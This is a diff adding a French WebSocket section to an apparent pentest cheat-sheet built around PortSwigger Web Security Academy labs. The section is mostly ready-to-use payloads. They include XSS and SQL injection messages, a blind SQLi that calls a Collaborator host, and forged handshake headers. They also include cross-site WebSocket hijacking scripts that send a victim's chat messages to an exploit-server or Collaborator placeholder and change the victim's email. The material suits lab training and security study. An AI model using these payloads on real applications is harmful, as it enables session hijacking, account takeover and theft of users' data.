@@ -108,6 +108,10 @@ Autres conventions :
   - [[#CSRF - Bypass du Referer]]
   - [[#CSRF - Injection de cookie]]
   - [[#CSRF - Encodage d'URL]]
+- [[#WebSocket]]
+  - [[#WebSocket - Altération des messages]]
+  - [[#WebSocket - Altération du handshake]]
+  - [[#WebSocket - Cross-site WebSocket hijacking]]
 - [[#Outils Burp transverses]]
   - [[#Outils Burp - Intruder]]
   - [[#Outils Burp - Turbo Intruder]]
@@ -2078,6 +2082,135 @@ Encodage typique dans un query param imbriqué :
 ```
 original : email=pwned@attacker.net&submit=1
 dans un postId : email=pwned%40attacker.net%26submit=1
+```
+
+## WebSocket
+
+Note détaillée : [[WebSockets]] ; fiches : [[WebSockets-altering-messages]], [[WebSockets-altering-handshake]], [[WebSockets-CSWSH]]
+
+**Quand l'utiliser** : l'application utilise une WebSocket (`wss://`, handshake avec `Upgrade: websocket`, réponse `101 Switching Protocols`). Tester trois surfaces : le contenu des messages, le handshake, et la logique de session héritée du handshake (CSWSH).
+**Détection** : dans Proxy > WebSockets history, repérer la direction et le format des messages. Dans HTTP history, confirmer que le handshake n'a que `Cookie: session=...` comme marqueur d'identité. Un `READY` du client suivi d'un rejeu serveur signale un CSWSH potentiel.
+
+Placeholders propres à cette section : `<LAB>` pour `<lab-id>.web-security-academy.net`, `<EXPLOIT>` pour `<exploit-id>.exploit-server.net`, `<COLLAB>` pour un sous-domaine Burp Collaborator, `<SIBLING>` pour un sous-domaine partageant l'eTLD+1 avec `<LAB>`.
+
+### WebSocket - Altération des messages
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| WS-M1 | Contenu de message rendu HTML côté destinataire | alert côté support ou autre user | voir aussi [[XSS]] pour des payloads alternatifs |
+| WS-M2 | HTML-encoding fait par le client avant l'envoi | payload brut arrive côté serveur après intercept | taper `<` et vérifier qu'il part en `&lt;` pour détecter ce besoin |
+| WS-M3 | Contenu stocké en base pour rejeu ultérieur | lignes supplémentaires visibles ou erreur SQL côté destinataire | voir [[#SQL injection]] pour les variantes par moteur |
+| WS-M4 | Faille blind (SQLi, XXE) dans un champ du message | hit DNS ou HTTP dans Collaborator | dépend des privilèges et du moteur |
+
+```json
+// WS-M1 xss via contenu de message
+{"message":"<img src=1 onerror='alert(1)'>"}
+// WS-M2 même payload mais posé via Burp Intercept (client → serveur)
+{"message":"<img src=1 onerror='alert(1)'>"}
+// WS-M3 sqli union dans un message stocké
+{"message":"' UNION SELECT username,password FROM users-- -"}
+// WS-M4 blind sqli via collaborator, oracle mysql
+{"message":"' AND LOAD_FILE(CONCAT('\\\\<MARQUEUR>.<COLLAB>\\a'))-- -"}
+```
+
+### WebSocket - Altération du handshake
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| WS-H1 | `X-Forwarded-For` consulté pour une IP allowlist ou blacklist | `101` au lieu de `401` quand le header est posé | ajouter le header dans Repeater avant Connect |
+| WS-H2 | Validation d'`Origin` par regex lax ou acceptation de `null` | `101` depuis une origine attaquante | tester `null` (iframe sandboxed), préfixe, suffixe, absence |
+| WS-H3 | Token signé dans la query du handshake qui a expiré | besoin de reconnecter avec un token frais | Burp WS Repeater > icône crayon > Reconnect |
+| WS-H4 | `Sec-WebSocket-Protocol` consommé comme flag applicatif | connexion ouverte avec un rôle autre que prévu | rare mais à tester si l'app pousse un sous-protocole |
+
+```http
+// WS-H1 handshake avec X-Forwarded-For forgé
+GET /chat HTTP/1.1
+Host: <LAB>
+Sec-WebSocket-Version: 13
+Sec-WebSocket-Key: wDqumtseNBJdhkihL6PW7w==
+Connection: keep-alive, Upgrade
+Cookie: session=<SESSION>
+Upgrade: websocket
+X-Forwarded-For: 1.1.1.1
+```
+
+```http
+// WS-H2 origin null (depuis iframe sandboxed, voir note ci-dessous)
+Origin: null
+```
+
+```html
+<!-- WS-H2 iframe pour générer Origin=null depuis une page attaquante -->
+<iframe sandbox="allow-scripts" srcdoc='<script>
+  var ws = new WebSocket("wss://<LAB>/chat");
+  ws.onmessage = e => fetch("https://<COLLAB>", {method:"POST",body:e.data});
+</script>'></iframe>
+```
+
+```http
+// WS-H4 sous-protocole forgé consommé comme flag
+Sec-WebSocket-Protocol: admin
+```
+
+### WebSocket - Cross-site WebSocket hijacking
+
+| Réf. | Situation | Signal attendu | Remarque |
+|---|---|---|---|
+| WS-C1 | Cookie session envoyé cross-site, aucun jeton dans le handshake | lignes `GET /exfil?msg=...` dans l'access log du `<EXPLOIT>` après Deliver to victim | lab PortSwigger "Cross-site WebSocket hijacking" |
+| WS-C2 | Même situation, sans exploit server disponible | hits dans Burp Collaborator > Poll now | `no-cors` pour éviter un blocage CORS sur le POST |
+| WS-C3 | L'application déclenche des actions sensibles via messages WS | effet observable côté compte victime | utile quand la lecture seule n'exfiltre rien d'intéressant |
+| WS-C4 | Rejeu serveur en plusieurs messages + action conditionnelle | logs exfil + action réussie en séquence | state machine côté attaquant, voir le script |
+| WS-C5 | Cookie en `SameSite=Strict`, XSS exploitable sur `<SIBLING>` | WS same-site depuis le sibling, cookie suit | combinaison avec [[CSRF-bypass-samesite]] CSRF-S3 |
+
+```html
+<!-- WS-C1 cswsh exfil minimal via exploit server -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => fetch('https://<EXPLOIT>/exfil?msg=' + encodeURIComponent(e.data));
+</script>
+```
+
+```html
+<!-- WS-C2 cswsh exfil via collaborator -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => fetch('https://<COLLAB>', {method:'POST', mode:'no-cors', body:e.data});
+</script>
+```
+
+```html
+<!-- WS-C3 cswsh envoi d'action au nom de la victime -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  ws.onopen = () => {
+    ws.send(JSON.stringify({action:'update_email', email:'pwned@attacker-exploit.net'}));
+  };
+</script>
+```
+
+```html
+<!-- WS-C4 cswsh lecture + action chainées -->
+<script>
+  var ws = new WebSocket('wss://<LAB>/chat');
+  var step = 0;
+  ws.onopen = () => ws.send('READY');
+  ws.onmessage = e => {
+    fetch('https://<EXPLOIT>/exfil?msg=' + encodeURIComponent(e.data));
+    if (step === 0 && e.data.includes('CONNECTED')) {
+      ws.send(JSON.stringify({action:'request_report'}));
+      step = 1;
+    }
+  };
+</script>
+```
+
+```javascript
+// WS-C5 cswsh depuis un sibling avec xss (injection reflétée exploitée)
+var ws = new WebSocket('wss://<LAB>/chat');
+ws.onopen = () => ws.send('READY');
+ws.onmessage = e => fetch('https://<EXPLOIT>/log?msg=' + encodeURIComponent(e.data));
 ```
 
 ## Outils Burp transverses
